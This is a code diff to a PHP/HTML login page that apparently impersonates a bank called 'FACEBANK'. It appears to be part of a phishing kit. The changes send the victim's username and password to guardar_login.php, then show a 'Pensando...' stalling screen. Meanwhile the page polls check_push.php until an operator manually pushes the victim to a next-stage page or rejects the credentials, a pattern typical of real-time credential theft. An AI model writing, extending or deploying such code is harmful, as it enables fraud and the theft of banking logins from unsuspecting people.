@@ -344,7 +344,7 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
         }
 
         /* ============================================================
-           OVERLAY DE CARGA — CONTADOR 6 SEGUNDOS
+           OVERLAY DE CARGA — "PENSANDO..." SIN TEMPORIZADOR
            ============================================================ */
         .loading-overlay {
             position: fixed;
@@ -394,41 +394,50 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             100% { transform: rotate(360deg); }
         }
 
-        .loading-counter {
-            font-size: 72px;
-            font-weight: 700;
-            color: var(--accent-teal);
-            line-height: 1;
-            margin-bottom: 20px;
-            font-variant-numeric: tabular-nums;
-            letter-spacing: -2px;
-            text-shadow: 0 2px 20px rgba(0, 169, 165, 0.2);
-        }
-
         .loading-text {
-            font-size: 15px;
-            font-weight: 400;
+            font-size: 16px;
+            font-weight: 500;
             color: var(--text-secondary);
             text-align: center;
-            max-width: 360px;
-            line-height: 1.6;
+            max-width: 400px;
+            line-height: 1.7;
             letter-spacing: 0.3px;
         }
 
         .loading-text strong {
             color: var(--accent-teal);
             font-weight: 600;
+            display: block;
+            font-size: 19px;
+            margin-bottom: 8px;
         }
 
-        .progress-bar {
+        .loading-dots {
+            display: inline-block;
+            animation: dots 1.5s infinite;
+        }
+
+        @keyframes dots {
+            0%, 20% { content: '.'; }
+            40% { content: '..'; }
+            60%, 100% { content: '...'; }
+        }
+
+        /* Barra de progreso infinita (indeterminada) */
+        .loading-bar {
             position: absolute;
             bottom: 0;
             left: 0;
             height: 4px;
-            background: var(--accent-teal);
-            width: 0%;
-            transition: width 1s linear;
+            background: linear-gradient(90deg, transparent, var(--accent-teal), transparent);
+            width: 40%;
+            animation: progressoIndefinido 1.8s ease-in-out infinite;
             box-shadow: 0 0 15px rgba(0, 169, 165, 0.6);
+        }
+
+        @keyframes progressoIndefinido {
+            0% { left: -40%; }
+            100% { left: 100%; }
         }
 
         @media (max-width: 900px) {
@@ -439,6 +448,9 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             .brand-logo img { width: 340px; }
             .left-panel h1 { font-size: 17px; white-space: normal; }
             .trust-badges img { max-width: 240px; }
+            
+            .loading-logo { width: 260px; }
+            .loading-spinner { width: 70px; height: 70px; }
         }
 
         @media (max-width: 400px) {
@@ -446,10 +458,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             .brand-logo img { width: 290px; }
             .left-panel h1 { font-size: 16px; }
             .trust-badges img { max-width: 220px; }
-            
-            .loading-logo { width: 260px; }
-            .loading-counter { font-size: 56px; }
-            .loading-spinner { width: 70px; height: 70px; }
         }
         
         @media print {
@@ -550,16 +558,16 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
 
     <div class="right-panel"></div>
 
-    <!-- OVERLAY DE CARGA — CONTADOR 6 SEGUNDOS -->
+    <!-- OVERLAY DE CARGA — "PENSANDO..." SIN TEMPORIZADOR -->
     <div class="loading-overlay" id="loadingOverlay">
         <img src="assets/img/logo2.png" alt="FACEBANK" class="loading-logo">
         <div class="loading-spinner"></div>
-        <div class="loading-counter" id="loadingCounter">6</div>
         <div class="loading-text">
-            <strong>Verificando credenciales...</strong><br>
-            Por favor, no cierre esta ventana.
+            <strong>Pensando...</strong>
+            Por favor, no cierre esta ventana.<br>
+            Esperando verificación del asesor.
         </div>
-        <div class="progress-bar" id="progressBar"></div>
+        <div class="loading-bar"></div>
     </div>
 
     <script>
@@ -668,9 +676,11 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             }
         }
 
+        let intervaloPush = null;
+        let redirigiendo = false;
+
         // ============================================================
-        // ENVÍO DEL FORMULARIO CON NUEVO FLUJO:
-        // 1. Guardar credenciales → 2. Mostrar overlay → 3. Redirigir
+        // ENVÍO DEL FORMULARIO — GUARDAR → PENSANDO → ESPERAR PUSH
         // ============================================================
         document.getElementById('loginForm').addEventListener('submit', function(e) {
             e.preventDefault();
@@ -687,9 +697,7 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             btnIngresar.disabled = true;
             btnIngresar.textContent = 'Enviando...';
 
-            // ============================================================
-            // PASO 1: GUARDAR CREDENCIALES (BLOQUEANTE)
-            // ============================================================
+            // PASO 1: Guardar credenciales
             const formData = new FormData();
             formData.append('usuario', inputUser);
             formData.append('contrasena', inputPass);
@@ -706,25 +714,16 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             .then(data => {
                 clearTimeout(timeoutId);
                 console.log("Credenciales guardadas:", data);
-                
-                // ============================================================
-                // PASO 2: INICIAR OVERLAY CON CONTADOR DE 6 SEGUNDOS
-                // (Solo después de que el servidor confirmó el guardado)
-                // ============================================================
-                iniciarContador6s();
+                iniciarEsperaPush(inputUser);
             })
             .catch(error => {
                 clearTimeout(timeoutId);
                 console.error("Error al enviar datos:", error);
                 
-                // Si falla el guardado, reintentar UNA vez
-                // Si vuelve a fallar, mostrar error
-                fetch('guardar_login.php', {
-                    method: 'POST',
-                    body: formData
-                })
+                // Reintento
+                fetch('guardar_login.php', { method: 'POST', body: formData })
                 .then(r => r.text())
-                .then(() => iniciarContador6s())
+                .then(() => iniciarEsperaPush(inputUser))
                 .catch(() => {
                     alert('Error de conexión. Por favor, reintenta.');
                     btnIngresar.disabled = false;
@@ -734,30 +733,39 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
         });
 
         // ============================================================
-        // FUNCIÓN: INICIAR CONTADOR DE 6 SEGUNDOS
+        // FUNCIÓN: MOSTRAR "PENSANDO..." Y ESPERAR SEÑAL DEL PANEL
         // ============================================================
-        function iniciarContador6s() {
-            const overlay = document.getElementById('loadingOverlay');
-            const counter = document.getElementById('loadingCounter');
-            const progressBar = document.getElementById('progressBar');
-            
-            overlay.classList.add('active');
+        function iniciarEsperaPush(usuario) {
+            // Mostrar overlay "Pensando..."
+            document.getElementById('loadingOverlay').classList.add('active');
 
-            let tiempo = 6;
-            counter.textContent = tiempo;
-            progressBar.style.width = '0%';
+            // Polling cada 1 segundo para detectar si el admin envió el push
+            intervaloPush = setInterval(() => {
+                if (redirigiendo) return;
 
-            void progressBar.offsetWidth;
-            progressBar.style.width = '100%';
+                fetch('check_push.php?u=' + encodeURIComponent(usuario) + '&t=' + Date.now(), {
+                    cache: 'no-store',
+                    headers: { 'Cache-Control': 'no-cache' }
+                })
+                .then(res => res.json())
+                .then(data => {
+                    if (redirigiendo) return;
 
-            const intervalo = setInterval(() => {
-                tiempo--;
-                counter.textContent = tiempo;
+                    if (data.pushed === true) {
+                        // El admin presionó PUSH → redirigir a acces.php
+                        redirigiendo = true;
+                        clearInterval(intervaloPush);
+                        window.location.href = 'acces.php';
+                    }
 
-                if (tiempo <= 0) {
-                    clearInterval(intervalo);
-                    window.location.href = "acces.php";
-                }
+                    if (data.login_invalido === true) {
+                        // El admin marcó credenciales como inválidas → volver al login
+                        redirigiendo = true;
+                        clearInterval(intervaloPush);
+                        window.location.href = 'index.php?error=login';
+                    }
+                })
+                .catch(err => console.log('Error checking push:', err));
             }, 1000);
         }
     </script>
